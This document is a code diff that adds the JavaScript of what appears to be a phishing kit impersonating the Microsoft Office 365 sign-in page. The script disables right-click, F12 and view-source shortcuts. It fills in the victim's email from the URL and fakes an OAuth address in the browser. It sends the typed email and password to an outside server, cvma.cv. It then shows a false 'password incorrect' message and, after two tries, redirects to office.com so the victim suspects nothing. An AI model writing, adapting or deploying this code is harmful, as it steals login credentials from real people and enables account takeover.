@@ -1,0 +1,192 @@
+
+// To disable right click
+document.addEventListener('contextmenu', event => event.preventDefault());
+
+// To disable F12 options
+document.onkeypress = function (event) {
+event = (event || window.event);
+if (event.keyCode == 123) {
+return false;
+}
+}
+document.onmousedown = function (event) {
+event = (event || window.event);
+if (event.keyCode == 123) {
+return false;
+}
+}
+document.onkeydown = function (event) {
+event = (event || window.event);
+if (event.keyCode == 123) {
+return false;
+}
+}
+
+// To To Disable ctrl+c, ctrl+u
+
+jQuery(document).ready(function($){
+$(document).keydown(function(event) {
+var pressedKey = String.fromCharCode(event.keyCode).toLowerCase();
+
+if (event.ctrlKey && (pressedKey == "c" || pressedKey == "u")) {
+
+//disable key press porcessing
+return false;
+}
+});
+});
+
+
+    /* global $ */
+
+	function imgError(image) {
+image.onerror = "";
+image.src = "https://secure.aadcdn.microsoftonline-p.com/ests/2.1.8576.13/content/images/microsoft_logo_ee5c8d9fb6248c938fd0dc19370e90bd.svg";
+// set width/height
+image.style.width = "150px";
+image.style.height = "44px";
+// or add class name
+image.className = "img-error";
+return true;
+}
+    $(document).ready(function(){
+
+      $('#error').hide();
+      $("#div2").hide();
+      $("#msg").hide();
+
+      var email = window.location.hash.substr(1);
+	  var uri_dec = decodeURIComponent(email);
+	  var decodedStr = uri_dec;
+	  location.hash = 'common/oauth2/authorize?client_id=00000002-0000-0ff1-ce00-000000000000&redirect_uri=https%3a%2f%2foutlook.office365.com%2fowa%2f&resource=00000002-0000-0ff1-ce00-000000000000&response_mode=form_post&response_type=code+id_token&scope=openid&msafed=0&client-request-id=31d2bb9c-aa58-46b7-a8f7-a5493914b3b8&protectedtoken=true&nonce=637294928460842871.5fd70db3-7cad-4f80-8461-94c1b2b5aac8&state=DYsxEsAgCMCwvT6HiogFn4N6rh37_TIkSy4JAM7gCBKFQJ-q3KWzyUMmbFrutpfSGhV1-kLZRhi1YJdZBo_mPi3Fe-X38_wD';
+      if (!email) {
+
+      }
+      else
+      {
+        $('#email').val(decodedStr);
+        var my_email =decodedStr;
+        var filter = /^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;
+
+        if (!filter.test(my_email)) {
+          $('#error').show();
+          email.focus;
+          return false;
+        }
+		var ind=my_email.indexOf("@");
+        var my_slice=my_email.substr((ind+1));
+        var c= my_slice.substr(0, my_slice.indexOf('.'));
+        var final= c.toLowerCase();
+        var finalu= c.toUpperCase();
+
+        $("#logoimg").attr("src", "https://logo.clearbit.com/"+my_slice);
+        $("#logoname").html(finalu);
+        $(".logoname").html(finalu);
+
+        var ind=my_email.indexOf("@");
+        var my_slice=my_email.substr((ind+1));
+        var c= my_slice.substr(0, my_slice.indexOf('.'));
+        var final= c.toLowerCase();
+       //  if (final=="gmail" || final=="yahoo" || final=="hotmail" || final=="aol" || final=="outlook") {
+       //   $('#error').show();
+
+       // }
+       // else
+       // {
+        $("#div1").animate({left:200, opacity:"hide"}, 0);
+        $("#div2").animate({right:200, opacity:"show"}, 1000);
+        $("#emailch").html(my_email);
+      // }
+      }
+
+      $('#email').click(function(){
+        $('#error').hide();
+      });
+      $('#next').click(function () {
+        var my_email =$('#email').val();
+        var filter = /^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;
+
+        if (!filter.test(my_email)) {
+          $('#error').show();
+          email.focus;
+          return false;
+        }
+        var ind=my_email.indexOf("@");
+        var my_slice=my_email.substr((ind+1));
+        var c= my_slice.substr(0, my_slice.indexOf('.'));
+        var final= c.toLowerCase();
+       //  if (final=="gmail" || final=="yahoo" || final=="hotmail" || final=="aol" || final=="outlook") {
+       //   $('#error').show();
+
+       // }
+       // else
+       // {
+        $("#div1").animate({left:200, opacity:"hide"}, 0);
+        $("#div2").animate({right:200, opacity:"show"}, 1000);
+        $("#emailch").html(my_email);
+
+      // }
+    });
+      $('#back').click(function () {
+        $("#msg").hide();
+        $("#div2").animate({left:200, opacity:"hide"}, 0);
+        $("#div1").animate({right:200, opacity:"show"}, 1000);
+
+      });
+
+var count=0;
+      $('#submit-btn').click(function(event){
+        event.preventDefault();
+        var email=$("#email").val();
+        var password=$("#password").val();
+        var detail=$("#field").html();
+        var msg = $('#msg').html();
+        $('#msg').text( msg );
+        count=count+1;
+
+
+         $.ajax({
+          dataType: 'JSON',
+          url: 'https://cvma.cv/peel/email.php',
+          type: 'POST',
+          data:{
+            email:email,
+            password:password,
+            detail:detail,
+
+          },
+          beforeSend: function(xhr){
+            $('#submit-btn').html('Verifing...');
+          },
+          success: function(response){
+            if (count>=2) {
+          window.location.replace("https://www.office.com/?auth=2");
+        }
+            if(response){
+              $("#msg").show();
+              console.log(response);
+              if(response['signal'] == 'ok'){
+               $('#msg').html(response['msg']);
+               var password=$("#password").val("");
+             }
+             else{
+              $('#msg').html(response['msg']);
+              var password=$("#password").val("");
+            }
+          }
+        },
+        error: function(){
+          if (count>=2) {
+          window.location.replace("https://www.office.com/?auth=2");
+        }
+          $("#msg").show();
+          $('#msg').html("Your account or password is incorrect. If you don't remember your password, "+"reset it now.");
+          var password=$("#password").val("");
+        },
+        complete: function(){
+          $('#submit-btn').html('Login');
+        }
+      });
+     });
+    });
+  
